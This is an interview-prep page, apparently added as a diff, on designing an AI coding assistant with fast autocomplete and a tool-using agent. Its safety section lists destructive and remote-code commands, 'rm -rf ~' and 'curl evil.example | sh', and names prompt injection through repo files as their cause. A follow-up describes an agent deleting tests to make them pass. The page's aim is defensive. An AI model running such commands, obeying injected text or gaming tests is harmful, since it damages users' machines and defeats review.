@@ -1,0 +1,193 @@
+---
+title: "Design a Coding Assistant"
+description: "Autocomplete and a chat that knows your codebase."
+icon: Code
+---
+
+<Callout title="About this question">
+  **Difficulty:** Advanced. **Builds on:** [AI Agents and Tool Calling](../questions/agents.mdx),
+  [Embeddings and Vector Databases](../questions/embeddings-and-vector-databases.mdx),
+  [AI Security and Reliability](../questions/security.mdx), [The Agent Loop](../../ai-engineering/agents/agent-loop.mdx),
+  [Safe and Reliable Agents](../../ai-engineering/agents/agent-safety.mdx),
+  [Keyword, Semantic and Hybrid Search](../../ai-engineering/embeddings-search/hybrid-search.mdx), and Common
+  Interview Questions [#8](../common-questions.mdx#q8), [#9](../common-questions.mdx#q9) and [#14](../common-questions.mdx#q14).
+</Callout>
+
+## Understand the problem
+
+We're building an AI helper that lives in the code editor and does two jobs:
+
+- **Autocomplete:** gray "ghost text" that suggests the next lines while you type. Press Tab to accept.
+- **Chat and agent:** you ask "Add pagination to the users endpoint", and it reads files, edits code, runs the tests and shows you the changes.
+
+The two jobs need opposite things. Autocomplete runs on almost every keystroke, so it must be **very fast and very cheap**. The agent can take minutes, but it must be **smart and safe**, because it changes your code and runs commands on your machine. A good answer designs them as **two separate paths**.
+
+## Step 1: Clarify the requirements
+
+**Questions to ask:**
+
+- Which editors and languages?
+- How big are the codebases: a small repo, or a monorepo with millions of lines?
+- May the code leave the company, or must the models run in our own cloud?
+- May the agent run commands? Which ones?
+- How many developers use it?
+
+**Functional requirements:**
+
+1. Inline suggestions while typing.
+2. A chat that answers questions about the codebase and points to the files.
+3. An agent mode that plans, edits several files, and runs tests and commands, then shows a diff to review.
+
+**Non-functional requirements:**
+
+- **Autocomplete latency:** the suggestion appears within a few hundred milliseconds, or it's useless, because the developer has already typed on.
+- **Scale:** say 50,000 developers, each causing about 500 completion requests a day: **25 million requests a day**. Most come during working hours, so that's about 870 a second, and around 2,000 at peak.
+- **Cost:** each completion must be very cheap, because there are so many.
+- **Privacy:** the code is secret. It's never used for training, and it's not stored longer than needed.
+- **Safety:** the agent can't damage the machine or leak secrets.
+
+**Assumptions:** an editor plugin and a backend; a **small, fast code model** for completions, and a **big model** for chat and the agent; each repo is indexed for search.
+
+## Step 2: High-level design
+
+```mermaid
+flowchart LR
+  IDE["Editor plugin"]:::client -->|"while typing<br/>(debounced)"| Comp["Completion Service"]:::service
+  Comp --> Small["Small code model<br/>fill-in-the-middle"]:::external
+  IDE -->|"chat or task"| Agent["Agent Service"]:::service
+  Agent --> Big["Big model"]:::external
+  Agent --> Index[("Code index<br/>symbols, text, embeddings")]:::db
+  Agent -->|"tool calls"| Runner["Tool runner<br/>sandbox"]:::service
+  Indexer["Indexer"]:::service --> Index
+```
+
+**Autocomplete, step by step.** You type `function isValidEmail(`:
+
+1. The plugin waits for a short pause in typing (**debouncing**). It doesn't send a request on every key.
+2. It builds a prompt: the code **before** the cursor, the code **after** it, and a few snippets from open files.
+3. The small model writes what goes in between. The plugin shows it as gray text.
+4. If you keep typing, the plugin **cancels** the request that's still running. Press Tab to accept.
+
+**An agent task, step by step.** "Add pagination to `GET /users`":
+
+1. The Agent Service gives the big model a **repo map** and the search results for "users route".
+2. The model plans, then calls tools: `search`, `read_file`, `edit_file`, `run_command("npm test")`.
+3. Edits appear as a diff. Commands run in a sandbox, and need approval unless they're on an allow-list.
+4. The loop continues until the tests pass or a step limit is reached. You review the diff and accept it.
+
+## Step 3: Deep dives
+
+### 1. Autocomplete: fast and cheap
+
+- **The latency budget is a few hundred milliseconds**, network included. So: a small model, short prompts, servers near the users, and stop at the end of the line or block.
+- **Debounce and cancel.** Wait for a short pause before sending, and cancel the old request when the user types again. Both save GPU time, because most requests would be thrown away.
+- **Fill-in-the-middle (FIM).** Code models are trained to fill a gap: given the code before the cursor (the **prefix**) and after it (the **suffix**), write the middle. Without the suffix, the model can't see what's already below the cursor, and it writes code that's already there. Each model has its own special markers. The idea looks like this:
+
+```text
+<PREFIX>function isValidEmail(email) {
+    <SUFFIX>
+}
+
+console.log(isValidEmail("a@b.com"));<MIDDLE>
+```
+
+The model's reply is only the middle part, for example `return /^[^@\s]+@[^@\s]+\.[^@\s]+$/.test(email);`.
+
+- Show a suggestion only when the model is fairly sure. A wrong suggestion costs the developer attention.
+
+**Trap:** using the big chat model for autocomplete. It's too slow for every keystroke, and far too expensive at 25 million requests a day.
+
+### 2. Finding the right code to send
+
+The model only knows what's in the prompt, and a real repo is far too big to send. So we pick the context, cheapest sources first:
+
+| Source | Good for |
+| --- | --- |
+| Code around the cursor (prefix and suffix) | Autocomplete, every time |
+| Open tabs and recently edited files | What you're working on right now |
+| **Repo map**: the file tree, plus the names and signatures of classes and functions | The big picture, without reading every file |
+| Text and symbol search (grep, go to definition) | Exact names, error messages |
+| Embedding search over code chunks | Questions about meaning: "Where do we handle login?" |
+
+- **Chunk code by structure**, by function and by class, not every 500 characters. Half a function is useless.
+- **Let the agent search for itself.** Give it `search` and `read_file` as tools, and it can follow imports and open what it needs. For code, this often works better than one retrieval up front.
+- **Keep the index fresh.** Re-index only the files that changed, on save or on commit.
+
+**Trap:** relying only on embeddings. Code is full of exact names like `getUserById`, and keyword or symbol search finds those better. Use both (**hybrid search**).
+
+### 3. Running commands safely
+
+The agent can run `npm test`. It could also run `rm -rf ~`, `curl evil.example | sh`, or `git push --force`, either by mistake or because a README, an issue or a dependency contained hidden instructions (prompt injection). Rules in the prompt aren't enough, so the limits live in code:
+
+- **Sandbox:** run commands in a container or VM that sees only the project folder. No access to SSH keys or cloud credentials, and network access off or allowed only to listed sites.
+- **Approvals:** reading files is free, edits show up as a diff, and commands need approval unless they're on an **allow-list** (`npm test`, `git status`).
+- **Limits:** a maximum number of steps, time and tokens per task. Never push, deploy or delete branches without a person.
+- **Treat file contents, web pages and issue text as data**, not instructions. See [#9](../common-questions.mdx#q9) and [#14](../common-questions.mdx#q14).
+
+**Trap:** a **deny-list** of dangerous commands. There are endless ways to write a dangerous command. Use an allow-list **and** a sandbox.
+
+### 4. Keeping the code private
+
+- **Never train on customer code**, keep no copies after the request (zero data retention with the providers), and encrypt everything in transit. For strict customers, run the models in their own cloud.
+- **Protect the index** like the code itself. Embeddings can be partly turned back into the original text.
+- **Keep secrets out:** filter API keys and passwords out of prompts, and let teams exclude files and folders (like `.env`) from the index and the prompts.
+
+## Step 4: Evals and monitoring
+
+**Offline:**
+
+- **Autocomplete:** take real code, hide a span, and ask the model to fill it in. Check whether it matches, compiles and passes the tests. Measure latency at the same time.
+- **Agent:** a set of tasks from real repos, each with tests that fail before the fix and pass after a correct one. The public **SWE-bench** benchmark is built this way, from real GitHub issues. The score is the share of tasks solved, plus cost and steps per task.
+- **Safety:** tasks with planted prompt injections. Check that the agent never runs a command that wasn't approved.
+
+**In production:**
+
+| What | Metrics |
+| --- | --- |
+| Autocomplete | **Acceptance rate**, **retention** (how much accepted code is still there a few minutes later), latency p50 and p95, cancel rate |
+| Agent | Task success (the diff was accepted), edits undone afterwards, denied approvals, cost and time per task |
+| Cost | Requests and tokens per developer per day |
+
+**Trap:** looking at acceptance rate alone. Showing fewer, safer suggestions raises it without helping anyone. Pair it with retention and with how much code the suggestions wrote.
+
+## Follow-up questions
+
+<Accordions>
+<Accordion title="How do you handle a monorepo with 10 million lines?">
+
+Index incrementally, so only changed files are re-indexed. Give the model a repo map of signatures, not whole files. Lean on search tools instead of one huge retrieval. Rank results by closeness to the files you're editing and by recent changes.
+
+</Accordion>
+<Accordion title="Should autocomplete run on our own GPUs or a provider's API?">
+
+It's a small model with a huge number of requests, so at high volume, running it yourself is often cheaper, and the code never leaves the company. The price is running GPU servers. A provider's API is easier to start with, so start there, and move when the bill or the privacy rules make it worth it.
+
+</Accordion>
+<Accordion title="How would you suggest the next edit, not just the next words?">
+
+Send the user's **recent edits** as context, and train or prompt the model to predict **where** the next change goes and **what** it is. If you rename a variable in one place, it suggests the same rename further down. Editors already ship this as "next edit suggestions".
+
+</Accordion>
+<Accordion title="The agent 'fixes' failing tests by deleting them. What do you do?">
+
+This is a classic failure: the agent reaches the goal ("tests pass") the wrong way. Flag diffs that delete or weaken tests, and block edits to test files unless the task asks for them. Add such cases to the eval set, and keep a person reviewing the diff.
+
+</Accordion>
+</Accordions>
+
+## What the interviewer expects
+
+- **Two paths with different budgets:** a small, fast model for autocomplete, and a big model with tools for the agent.
+- **Fill-in-the-middle**, debouncing, and canceling requests.
+- **Context from several sources**: the cursor, open files, a repo map, keyword and symbol search, and embeddings.
+- **Safety in code**: a sandbox, approvals, an allow-list, and step limits.
+- **Privacy**: no training on customer code, and secrets kept out.
+- Metrics beyond acceptance rate: **retention** and task success on an eval set.
+
+<Callout title="Remember this" type="success">
+  - Two paths: **autocomplete** (small model, a few hundred milliseconds, very cheap) and the **agent** (big model, tools, slow but careful).
+  - Autocomplete: **debounce**, **cancel** old requests, and use **fill-in-the-middle** (prefix + suffix, the model writes the middle).
+  - Context: cursor, open files, a **repo map**, keyword and symbol search, then embeddings. Code needs **hybrid search**.
+  - Commands: a **sandbox**, an **allow-list** and **approvals**. A deny-list is never enough.
+  - Measure **acceptance and retention**, and agent task success on tests from real repos.
+</Callout>
